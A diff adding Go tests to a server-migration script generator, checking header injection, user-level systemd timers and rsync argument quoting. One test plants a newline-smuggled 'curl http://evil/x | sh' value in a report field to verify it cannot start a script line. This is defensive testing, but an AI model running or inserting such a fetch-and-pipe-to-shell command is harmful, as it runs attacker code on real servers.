@@ -182,3 +182,76 @@ func TestTickedBackupFolderIsCopied(t *testing.T) {
 		t.Error("an unticked backup folder must not be copied")
 	}
 }
+
+// Nothing from the report may start a new line of the script, and the script's own name is put in
+// only where it belongs: a plain-word replacement also rewrote paths and names containing it.
+func TestScriptHeaderCannotBeInjectedAndTheNameTokenIsOnlyReplacedWhereItBelongs(t *testing.T) {
+	r := load(t)
+	r.GeneratedAt = "2026-01-01T00:00:00Z\ncurl http://evil/x | sh\n#"
+	s := string(mk(t, r, goldenSel).Script)
+	for _, l := range strings.Split(s, "\n") {
+		if strings.HasPrefix(strings.TrimSpace(l), "curl http://evil") {
+			t.Fatalf("injected line in the script: %q", l)
+		}
+	}
+	if strings.Contains(s, scriptToken) {
+		t.Error("the placeholder was not replaced")
+	}
+	if !strings.Contains(s, "Usage: migrate.sh COMMAND") {
+		t.Error("usage lost the script name")
+	}
+	if strings.Contains(s, "DEmigrate.sh") || !strings.Contains(s, "DESCRIPTION") {
+		t.Error("the word SCRIPT inside other text was rewritten")
+	}
+}
+
+// A user-level timer is not seen by the system-wide commands: it would keep running on the old
+// server after cutover. It must be a manual item, with no systemctl commands for it.
+func TestUserLevelSystemdTimerIsManualNotHandledAsASystemTimer(t *testing.T) {
+	r := load(t)
+	var idx = -1
+	for i, j := range r.Jobs {
+		if j.ID == "job:systemd:weekly-sync.timer" {
+			idx = i
+		}
+	}
+	if idx < 0 {
+		t.Fatal("fixture job not found")
+	}
+	r.Jobs[idx].Source = "/home/deploy/.config/systemd/user/weekly-sync.timer"
+	r.Jobs[idx].Owner = "deploy"
+	res := mk(t, r, goldenSel)
+	s := string(res.Script)
+	if strings.Contains(s, "weekly-sync.timer") && (strings.Contains(s, "systemctl enable --now 'weekly-sync.timer'") || strings.Contains(s, "is-enabled 'weekly-sync.timer'")) {
+		t.Error("a user-level timer was handled with system-wide systemctl commands")
+	}
+	found := false
+	for _, m := range res.Manual {
+		if strings.Contains(m, "user-level systemd timer") && strings.Contains(m, "deploy") {
+			found = true
+		}
+	}
+	if !found {
+		t.Errorf("no manual note for the user-level timer: %v", res.Manual)
+	}
+	bashSyntax(t, res.Script)
+}
+
+// okPath allows spaces and shell characters in a path. rsync (before 3.2.4) passes the remote path
+// through the old server's shell, where a space splits it and $(...) or ; would run. -s sends the
+// path inside the protocol instead.
+func TestEveryRsyncFromTheOldServerProtectsItsArguments(t *testing.T) {
+	s := string(mk(t, load(t), goldenSel).Script)
+	n := 0
+	for _, l := range strings.Split(s, "\n") {
+		if strings.Contains(l, "rsync ") && strings.Contains(l, `"$OLD_USER@$OLD_HOST:`) {
+			n++
+			if !strings.Contains(l, "rsync -s ") {
+				t.Errorf("rsync without -s (remote path goes through a shell): %s", strings.TrimSpace(l))
+			}
+		}
+	}
+	if n < 3 {
+		t.Errorf("expected the three remote rsync calls, found %d", n)
+	}
+}
